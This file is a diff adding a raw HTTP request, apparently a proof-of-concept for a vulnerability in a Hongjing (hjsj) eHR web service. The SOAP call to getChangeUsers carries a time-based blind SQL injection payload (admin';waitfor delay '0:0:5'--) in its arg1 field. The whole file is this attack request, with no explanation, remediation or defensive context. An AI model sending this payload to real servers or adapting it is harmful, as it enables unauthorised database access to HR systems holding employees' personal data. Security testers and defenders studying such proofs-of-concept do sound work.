@@ -1,0 +1,21 @@
+POST /services/HrChangeInfoService HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Type: application/xml; charset=utf-8
+Content-Length: 378
+
+<soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" 
+                  xmlns:hr="http://www.hjsj.com/HrChangeInfoService">
+   <soapenv:Header/>
+   <soapenv:Body>
+      <hr:getChangeUsers>
+         <arg0>
+</arg0>
+         <arg1>admin';waitfor delay '0:0:5'--</arg1>
+         <arg2>1</arg2>
+      </hr:getChangeUsers>
+   </soapenv:Body>
+</soapenv:Envelope>
